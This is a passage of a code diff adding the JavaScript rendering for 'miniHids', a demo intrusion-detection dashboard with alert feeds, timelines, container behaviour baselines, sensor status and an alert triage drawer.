+  const nodes = C.map(c => {
+    const [x, y] = at[c.name], mine = open.filter(a => a.box === c.name), state = stateOf(c);
+    const color = mine.some(a => a.t === "crit") ? "var(--crit)" : mine.length || state === "review" ? "var(--new)" : state === "learning" ? "var(--ink3)" : "var(--accent)";
+    const go = () => set({page:"boxes", box:c.name});
+    return tip(g({class:"node-hit", tabindex:0, role:"button", "aria-label":`${c.name}: ${mine.length}`, onclick:go, onkeydown:e => { if (e.key === "Enter") go(); }},
+      mine.length ? h("circle", {cx:x, cy:y, r:15, fill:"none", stroke:color, "stroke-width":2, class:"ping"}) : null,
+      h("circle", {class:"body", cx:x, cy:y, r:15, fill:"var(--panel)", stroke:color, "stroke-width":2, "stroke-dasharray":state === "learning" ? "3 3" : "none"}),
+      h("path", {d:`M${x},${y - 7}l6,3.5v7l-6,3.5l-6,-3.5v-7z`, fill:"none", stroke:color, "stroke-width":1.4}),
+      h("text", {x, y:y + (y < cy - 20 ? -23 : 31), "text-anchor":"middle"}, c.name)),
+      `${c.name}  |  ${c.image}  |  ${mine.length} ${t.openA}`);
+  });
+  const spokes = C.map(c => h("line", {x1:cx, y1:cy, x2:at[c.name][0], y2:at[c.name][1], stroke:"var(--line)"}));
+  const svg = h("svg", {class:"map", viewBox:"0 0 830 460"},
+    [60, 115].map(r => h("ellipse", {cx, cy, rx:r * 1.35, ry:r, fill:"none", stroke:"var(--line)"})),
+    h("ellipse", {cx, cy, rx:265, ry:196, fill:"none", stroke:"var(--accent)", "stroke-dasharray":"10 7", opacity:.45}),
+    g({class:"sweep", "aria-hidden":"true"}, h("path", {d:`M${cx},${cy}L${cx},${cy - 150}A150,150 0 0 1 ${cx + 106},${cy - 106}z`, fill:"var(--accent)", opacity:.09}),
+      h("line", {x1:cx, y1:cy, x2:cx, y2:cy - 150, stroke:"var(--accent)", opacity:.5})),
+    spokes, links,
+    h("path", {d:`M${cx},${cy - 26}l23,9v15c0,14-10,23-23,29c-13-6-23-15-23-29v-15z`, fill:"var(--sunk)", stroke:"var(--accent)", "stroke-width":2}),
+    h("text", {x:cx, y:cy + 4, "text-anchor":"middle"}, "srv-01"),
+    h("text", {x:735, y:34, "text-anchor":"middle", class:"dim"}, t.ext), nodes);
+  return panel([h("h2", {}, t.map), h("div", {class:"legend"}, h("span", {}, h("span", {class:"sw", style:"background:var(--accent)"}), t.mOk),
+      h("span", {}, h("span", {class:"shape new"}), t.tNew), h("span", {}, h("span", {class:"shape crit"}), t.tCrit))],
+    h("div", {style:"padding:8px 12px 12px"}, h("p", {class:"sub", style:"margin:0"}, t.mapSub), svg));
+}
+
+function feed() {
+  const clock = hours => new Date(Date.now() - hours * 3600e3).toTimeString().slice(0, 8);
+  const list = A.filter(a => a.h <= S.range).sort((x, y) => x.h - y.h);
+  return panel([h("h2", {}, t.feed), h("span", {class:"pulse" + (S.fault ? " bad" : "")})],
+    list.length ? h("ul", {class:"feed"}, list.map(a => h("li", {class:a.t}, h("button", {onclick:() => set({open:a.id})},
+      h("time", {}, clock(a.h)), h("b", {class:"lvl"}, a.t === "crit" ? "CRIT" : "NEW"),
+      h("span", {class:"msg"}, `${a.box}  ${a.bin}${a.target ? " → " + a.target : ""}`, h("span", {}, h("bdi", {}, title(a)))))))) : h("div", {class:"empty"}, t.none));
+}
+
+// marks too close to tell apart step aside instead of covering each other
+const crowd = (lane, i, span) => lane.slice(0, i).filter(a => (lane[i].h - a.h) / span < .02).length;
+
+function timeline() {
+  const span = S.range, inRange = A.filter(a => a.h <= span);
+  const head = [h("h2", {}, t.timeline), h("div", {class:"legend"},
+      h("span", {}, h("span", {class:"shape new"}), t.tNew), h("span", {}, h("span", {class:"shape crit"}), t.tCrit), h("span", {class:"sub"}, t.tClosed)),
+    h("button", {class:"btn", onclick:() => set({table:!S.table})}, S.table ? t.asChart : t.asTable)];
+  if (S.table) return panel(head, alertTable(inRange));
+  const ticks = [4, 3, 2, 1].map(i => span / 4 * i).map(x => span === 1 ? `-${x * 60}m` : span === 24 ? `-${x}h` : `-${x / 24}d`);
+  return panel(head, h("div", {class:"lanes"},
+    h("p", {class:"sub"}, t.timelineSub),
+    C.map(c => h("div", {class:"lane"},
+      h("button", {class:"name", onclick:() => set({page:"boxes", box:c.name})}, c.name),
+      h("div", {class:"track" + (stateOf(c) === "learning" ? " learn" : "")},
+        inRange.filter(a => a.box === c.name).sort((x, y) => x.h - y.h).map((a, i, lane) => tip(h("button", {class:"mark" + (a.status !== "open" ? " closed" : ""),
+          style:`left:${100 - a.h / span * 97 - 1.5}%;margin-left:${-11 - 15 * crowd(lane, i, span)}px`, "aria-label":`${a.box}: ${title(a)}`, onclick:() => set({open:a.id})},
+          h("span", {class:`shape ${a.t}`})), `${title(a)} — ${subject(a)} (${ago(a.h)})`))))),
+    h("div", {class:"axis"}, h("div", {}), h("div", {}, [...ticks, t.now].map(x => h("span", {}, x))))));
+}
+
+function kpis() {
+  const open = openAlerts(), watched = C.filter(c => stateOf(c) === "watching").length;
+  const cell = (label, value, note) => h("div", {class:"kpi"}, h("div", {class:"l"}, label), h("div", {class:"v"}, value), h("div", {class:"sub"}, note));
+  const crit = open.filter(a => a.t === "crit").length, fresh = open.length - crit;
+  const level = crit || S.fault ? 2 : fresh ? 1 : 0;
+  const threat = h("div", {class:"kpi threat" + ["  low", " mid", ""][level]}, h("div", {class:"l"}, t.threat), h("div", {class:"v"}, t.lvl[level]),
+    h("div", {class:"levels", "aria-hidden":"true"}, [0, 1, 2].map(i => h("i", {class:i <= level ? "on" : ""}))), h("div", {class:"sub"}, t.because(crit, fresh)));
+  return h("section", {class:"panel kpis"}, threat,
+    cell(t.kWatched, [String(watched), h("small", {}, `${t.of} ${C.length}`)], `${C.filter(c => stateOf(c) === "review").length} ${t.reviewS}`),
+    cell(t.kRate, ["0.38", h("small", {}, t.perH)], t.target),
+    cell(t.kSensors, [S.fault ? "3" : "4", h("small", {}, `${t.of} 4`)], S.fault ? t.partly : t.running));
+}
+
+function overview() {
+  const waiting = C.filter(c => stateOf(c) !== "watching");
+  return [kpis(), h("div", {class:"scope"}, hostMap(), feed()), timeline(), h("div", {class:"two"},
+    panel([h("h2", {}, t.latest), h("button", {class:"btn", onclick:() => set({page:"alerts"})}, t.all)], alertTable(openAlerts().slice(0, 4))),
+    panel([h("h2", {}, t.attention)], h("table", {}, h("tbody", {}, waiting.map(c => h("tr", {},
+      h("td", {}, code(c.name), h("div", {class:"sub"}, stateOf(c) === "review" ? t.review : t.left(c.left))),
+      h("td", {class:"tight"}, stateOf(c) === "review"
+        ? h("button", {class:"btn primary", onclick:() => set({page:"boxes", box:c.name})}, t.reviewBtn)
+        : h("div", {class:"meter"}, h("i", {style:`width:${(72 - c.left) / 72 * 100}%`}))))))))) ];
+}
+
+function filtered() {
+  const q = S.q.toLowerCase();
+  return A.filter(a => (!S.fBox || a.box === S.fBox) && (!S.fType || a.t === S.fType) && (!S.fStatus || a.status === S.fStatus)
+    && (!q || [a.box, a.bin, a.parent, a.target, a.ev, a.rule].join(" ").toLowerCase().includes(q)));
+}
+
+function select(value, key, options) {
+  return h("select", {"aria-label":options[0][1], onchange:e => set({[key]:e.target.value, sel:new Set()})},
+    options.map(([v, label]) => h("option", {value:v, selected:v === value}, label)));
+}
+
+function alertsPage() {
+  const list = filtered(), ids = [...S.sel];
+  return [panel([h("div", {class:"filters"},
+      h("input", {type:"search", id:"q", value:S.q, placeholder:t.search, "aria-label":t.search, oninput:e => set({q:e.target.value})}),
+      select(S.fBox, "fBox", [["", t.allBoxes], ...C.map(c => [c.name, c.name])]),
+      select(S.fType, "fType", [["", t.allTypes], ["new", t.tNew], ["crit", t.tCrit]]),
+      select(S.fStatus, "fStatus", [["", t.allStatus], ["open", t.open], ["normal", t.normal], ["dangerous", t.dangerous]])),
+    h("span", {class:"sub", style:"margin-inline-start:auto"}, ids.length ? t.selected(ids.length) : ""),
+    h("button", {class:"btn", disabled:!ids.length, onclick:() => mark(ids, "normal")}, t.markN),
+    h("button", {class:"btn danger", disabled:!ids.length, onclick:() => mark(ids, "dangerous")}, t.markD)],
+    alertTable(list, {select:true})),
+    h("div", {class:"sub"}, h("span", {class:"kbd"}, "J"), " ", h("span", {class:"kbd"}, "K"), ` ${t.keys}   `,
+      h("span", {class:"kbd"}, "N"), ` ${t.keysN}   `, h("span", {class:"kbd"}, "D"), ` ${t.keysD}`)];
+}
+
+const KINDS = ["exec","connect","listen","write"];
+const total = c => KINDS.reduce((n, k) => n + c.k[k], 0);
+const stack = c => tip(h("div", {class:"stack", tabindex:0, role:"img", "aria-label":KINDS.map(k => `${t.kind[k]} ${c.k[k]}`).join(", ")},
+  KINDS.filter(k => c.k[k]).map(k => h("i", {style:`flex:${c.k[k]};background:var(--k-${k})`}))), KINDS.map(k => `${t.kind[k]} ${c.k[k]}`).join("  |  "));
+const kindLegend = () => h("div", {class:"legend"}, KINDS.map(k => h("span", {}, h("span", {class:"sw", style:`background:var(--k-${k})`}), t.kind[k])));
+const stateBadge = c => { const s = stateOf(c); return h("span", {class:"badge" + (s === "watching" ? " good" : s === "review" ? " new" : "")}, s === "watching" ? t.watching : s === "review" ? t.reviewS : `${t.learnS}، ${t.left(c.left)}`); };
+
+function boxesPage() {
+  if (S.box) return boxPage(C.find(c => c.name === S.box));
+  return [panel([h("h2", {}, t.boxes), kindLegend()], h("div", {class:"table-wrap"}, h("table", {},
+    h("thead", {}, h("tr", {}, [t.box, t.image, t.state, t.behaviours, "", t.openA].map(x => h("th", {}, x)))),
+    h("tbody", {}, C.map(c => { const n = openAlerts().filter(a => a.box === c.name).length; return h("tr", {class:"click", tabindex:0,
+        onclick:() => set({box:c.name}), onkeydown:e => { if (e.key === "Enter") set({box:c.name}); }},
+      h("td", {class:"tight"}, code(c.name)), h("td", {class:"tight"}, code(c.image), h("div", {class:"sub"}, code(`sha256:${c.id}`))),
+      h("td", {class:"tight"}, stateBadge(c)), h("td", {}, stack(c)), h("td", {class:"tight"}, String(total(c))),
+      h("td", {class:"tight"}, n ? h("span", {class:"badge new"}, String(n)) : h("span", {class:"sub"}, "0"))); })))))];
+}
+
+function curve(c) {
+  const W = 600, H = 160, pad = 28, data = c.learned, max = Math.ceil(Math.max(...data) / 10) * 10;
+  const x = i => pad + i * (W - pad - 10) / 11, y = v => H - 20 - v / max * (H - 32);
+  const line = data.map((v, i) => `${i ? "L" : "M"}${x(i)},${y(v)}`).join("");
+  const svg = h("svg", {class:"curve", viewBox:`0 0 ${W} ${H}`, preserveAspectRatio:"none", role:"img", "aria-label":`${t.curve}: ${data[0]} → ${data.at(-1)}`, style:"direction:ltr"},
+    [0, max / 2, max].map(v => [h("line", {x1:pad, x2:W - 10, y1:y(v), y2:y(v), stroke:"var(--line)"}), h("text", {x:0, y:y(v) + 4}, String(v))]),
+    h("path", {d:line, fill:"none", stroke:"var(--k-exec)", "stroke-width":2, "vector-effect":"non-scaling-stroke"}),
+    data.map((v, i) => tip(h("circle", {cx:x(i), cy:y(v), r:6, fill:"transparent", tabindex:0}), `${i * 6 + 6} h: ${v}`)),
+    h("circle", {cx:x(data.length - 1), cy:y(data.at(-1)), r:4, fill:"var(--k-exec)"}),
+    [0, 4, 8, 11].map(i => h("text", {x:x(i), y:H - 4, "text-anchor":"middle"}, `${i * 6 + 6}h`)));
+  const settled = data.at(-1) - data.at(-3) <= 1;
+  return panel([h("h2", {}, t.curve), h("span", {class:"badge " + (settled ? "good" : "new")}, settled ? t.settled : t.rising)],
+    h("div", {style:"padding:10px 16px"}, h("p", {class:"sub", style:"margin:0 0 6px"}, t.curveSub), svg));
+}
+
+function boxPage(c) {
+  const rows = KINDS.map(k => Array.from({length:Math.min(c.k[k], SAMPLE[k].length)}, (_, i) => ({k, v:SAMPLE[k][i]}))).flat();
+  return [h("div", {class:"filters"}, h("button", {class:"btn", onclick:() => set({box:null})}, t.back),
+      h("h1", {}, h("bdi", {}, c.name)), code(c.image), stateBadge(c), h("span", {style:"margin-inline-start:auto"}),
+      stateOf(c) === "review" ? h("button", {class:"btn primary", onclick:() => set({approved:new Set([...S.approved, c.name])})}, t.approve) : null),
+    h("div", {class:"two"}, curve(c),
+      panel([h("h2", {}, t.behaviours), h("span", {class:"sub"}, String(total(c)))], h("table", {}, h("tbody", {}, KINDS.map(k => h("tr", {},
+        h("td", {class:"tight"}, h("span", {class:"legend"}, h("span", {}, h("span", {class:"sw", style:`background:var(--k-${k})`}), t.kind[k]))),
+        h("td", {}, h("div", {class:"meter", style:"width:100%"}, h("i", {style:`width:${c.k[k] / Math.max(...KINDS.map(x => c.k[x])) * 100}%;background:var(--k-${k})`}))),
+        h("td", {class:"tight"}, String(c.k[k])))))))),
+    panel([h("h2", {}, t.learnedList), kindLegend()], h("div", {class:"table-wrap"}, h("table", {}, h("tbody", {}, rows.map(r => {
+      const key = `${c.name}|${r.k}|${r.v}`, gone = S.gone.has(key);
+      return h("tr", {}, h("td", {class:"tight"}, h("span", {class:"sw", style:`display:inline-block;background:var(--k-${r.k});margin-inline-end:8px`}), t.kind[r.k]),
+        h("td", {style:gone ? "text-decoration:line-through;opacity:.5" : ""}, code(r.v)),
+        h("td", {class:"tight", style:"text-align:end"}, gone ? h("span", {class:"sub"}, t.removed) : h("button", {class:"btn", onclick:() => set({gone:new Set([...S.gone, key])})}, t.remove)));
+    })))), total(c) > rows.length ? h("div", {class:"empty"}, t.more(total(c) - rows.length)) : null)];
+}
+
+function sensorsPage() {
+  const rows = [["Falco 0.45.2", 0, 4, false], ["Tetragon 1.8.0", 1, S.fault ? 612 : 1, S.fault], ["docker-proxy", 2, 11, false], ["core", 3, 6, false]];
+  return [panel([h("h2", {}, t.sensors)], h("div", {class:"table-wrap"}, h("table", {},
+      h("thead", {}, h("tr", {}, [t.sName, t.sRole, t.sLast, t.status].map(x => h("th", {}, x)))),
+      h("tbody", {}, rows.map(([name, role, sec, bad]) => h("tr", {}, h("td", {class:"tight"}, code(name)), h("td", {}, t.roles[role]), h("td", {class:"tight"}, t.sec(sec)),
+        h("td", {class:"tight"}, h("span", {class:"badge " + (bad ? "crit" : "good")}, bad ? t.down : t.ok)))))))),
+    panel([h("h2", {}, t.counters)], h("div", {class:"kpis", style:"grid-template-columns:repeat(3,minmax(0,1fr))"},
+      [0, 0, 0].map((v, i) => h("div", {class:"kpi"}, h("div", {class:"v"}, String(v)), h("div", {class:"sub"}, t.cn[i])))))];
+}
+
+function settingsPage() {
+  return [panel([h("h2", {}, t.settings)], h("div", {style:"padding:16px"},
+    h("dl", {}, h("dt", {}, t.setL), h("dd", {}, t.setLv), h("dt", {}, t.setN), h("dd", {}, t.setNv),
+      h("dt", {}, t.setO), h("dd", {}, code("minihids-core-1  minihids-falco-1  minihids-tetragon-1  minihids-docker-proxy-1"))),
+    h("p", {class:"sub"}, t.setHow)))];
+}
+
+function drawer() {
+  const a = A.find(x => x.id === S.open);
+  if (!a) return null;
+  const c = C.find(x => x.name === a.box), rule = a.t === "crit", verb = rule ? "rule" : a.kind;
+  const node = (label, value, cls) => h("div", {class:"node" + (cls ? ` ${cls}` : "")}, h("span", {class:"sub"}, label), code(value));
+  return [h("div", {class:"scrim", onclick:() => set({open:null})}),
+    h("div", {class:"drawer", role:"dialog", "aria-modal":"true", "aria-label":title(a)},
+      h("header", {}, h("div", {}, badge(a), h("h2", {style:"margin-top:6px;font-size:16px"}, h("bdi", {}, title(a))), h("span", {class:"sub"}, code(a.box))),
+        h("button", {class:"btn", onclick:() => set({open:null})}, t.close)),
+      h("div", {class:"body"},
+        h("div", {}, h("h2", {style:"margin-bottom:8px"}, t.chain), h("div", {class:"chain"},
+          node(t.parentL, a.parent), h("div", {class:"edge"}, t.started),
+          node(t.binL, a.bin, a.target ? null : a.t),
+          a.target ? [h("div", {class:"edge"}, t.did2[verb]), node(t.targetL[verb], a.target, a.t)] : null)),
+        h("div", {}, h("h2", {style:"margin-bottom:8px"}, t.cmd), h("pre", {}, a.ev)),
+        h("div", {}, h("h2", {style:"margin-bottom:8px"}, t.details), h("dl", {},
+          h("dt", {}, t.source), h("dd", {}, rule ? t.srcF : t.srcP), h("dt", {}, t.count), h("dd", {}, `×${a.n}`),
+          h("dt", {}, t.first), h("dd", {}, ago(a.h + (a.n > 1 ? .2 : 0))), h("dt", {}, t.last), h("dd", {}, ago(a.h)),
+          h("dt", {}, t.status), h("dd", {}, statusBadge(a.status)), h("dt", {}, t.image), h("dd", {}, code(c.image)))),
+        rule ? null : h("div", {}, h("h2", {style:"margin-bottom:8px"}, t.usual), h("div", {style:"margin-bottom:8px"}, stack(c)), kindLegend())),
+      h("footer", {},
+        h("button", {class:"btn primary", onclick:() => mark([a.id], "normal")}, rule ? t.closeIt : t.addUsual),
+        h("button", {class:"btn danger", onclick:() => mark([a.id], "dangerous")}, t.danger),
+        h("span", {class:"sub"}, t.noblock)))];
+}
+
+const PAGES = {overview, alerts:alertsPage, boxes:boxesPage, sensors:sensorsPage, settings:settingsPage};
+const ICONS = {overview:"M3 3h8v8H3zM13 3h8v5h-8zM13 10h8v11h-8zM3 13h8v8H3z", alerts:"M12 3a6 6 0 0 0-6 6v5l-2 3h16l-2-3V9a6 6 0 0 0-6-6zM10 20a2 2 0 0 0 4 0",
+  boxes:"M12 3l9 5v8l-9 5-9-5V8zM3 8l9 5 9-5M12 13v8", sensors:"M2 12h4l3-8 6 16 3-8h4", settings:"M4 7h10M18 7h2M4 17h2M10 17h10M16 5v4M8 15v4"};
+const icon = d => h("svg", {width:17, height:17, viewBox:"0 0 24 24", "aria-hidden":"true"}, h("path", {d, fill:"none", stroke:"currentColor", "stroke-width":1.8, "stroke-linejoin":"round", "stroke-linecap":"round"}));
+
+function render() {
+  t = T[S.lang];
+  const root = document.documentElement;
+  root.lang = S.lang; root.dir = S.lang === "ar" ? "rtl" : "ltr"; root.dataset.theme = S.dark ? "dark" : "light";
+  const focused = document.activeElement?.id, caret = document.activeElement?.selectionStart;
+  document.querySelector(".tip")?.remove();
+  const open = openAlerts().length;
+  const nav = h("aside", {}, h("div", {class:"logo"}, icon("M12 2l8 3v6c0 5-3.5 9-8 11-4.5-2-8-6-8-11V5z"), "miniHids"),
+    h("nav", {}, Object.keys(PAGES).map(p => h("button", {"aria-current":S.page === p ? "page" : false, onclick:() => set({page:p, box:null, sel:new Set()})},
+      icon(ICONS[p]), h("span", {}, t[p]), p === "alerts" && open ? h("span", {class:"n"}, String(open)) : null))),
+    h("div", {class:"host"}, h("b", {}, "srv-01"), h("span", {class:"pulse" + (S.fault ? " bad" : "")}), S.fault ? t.partly : t.running));
+  const top = h("div", {class:"top"}, h("h1", {}, t[S.page]), h("span", {class:"demo"}, t.demo),
+    h("button", {class:"btn", onclick:() => set({fault:!S.fault})}, S.fault ? t.unfault : t.fault),
+    S.page === "overview" ? h("div", {class:"seg", role:"group"}, [1, 24, 168].map(r => h("button", {"aria-pressed":String(S.range === r), onclick:() => set({range:r})}, t.range[r]))) : null,
+    h("button", {class:"btn", onclick:() => set({lang:S.lang === "ar" ? "en" : "ar"})}, S.lang === "ar" ? "English" : "العربية"),
+    h("button", {class:"btn", "aria-label":"theme", onclick:() => set({dark:!S.dark})}, S.dark ? "☀" : "☾"));
+  const banner = S.fault ? h("div", {class:"banner", role:"alert"}, h("span", {class:"shape crit"}), h("span", {style:"margin-inline-end:auto"}, t.faultText),
+    h("button", {class:"btn", onclick:() => set({page:"sensors", box:null})}, t.toSensors)) : null;
+  document.getElementById("root").replaceChildren(...[h("div", {class:"shell"}, nav, h("div", {style:"min-width:0"}, top, h("main", {}, banner, PAGES[S.page]()))),
+    drawer(), S.toast ? h("div", {class:"toast", role:"status"}, S.toast) : null].flat(Infinity).filter(Boolean));
+  if (focused === "q") { const q = document.getElementById("q"); q.focus(); q.setSelectionRange(caret, caret); }
+}
+
+addEventListener("keydown", e => {
+  if (e.target.matches("input,select") || e.ctrlKey || e.metaKey) return;
+  if (e.key === "Escape") return set({open:null});
+  if (S.page !== "alerts") return;
+  const list = filtered(), at = list.findIndex(a => a.id === S.open);
+  const key = e.code.replace("Key", "");
+  if (key === "J" || key === "K") { const next = list[Math.max(0, Math.min(list.length - 1, at + (key === "J" ? 1 : -1)))]; if (next) set({open:next.id}); }
+  if (S.open && key === "N") mark([S.open], "normal");
+  if (S.open && key === "D") mark([S.open], "dangerous");
+});
+render();
+</script>
+</body>
+</html>
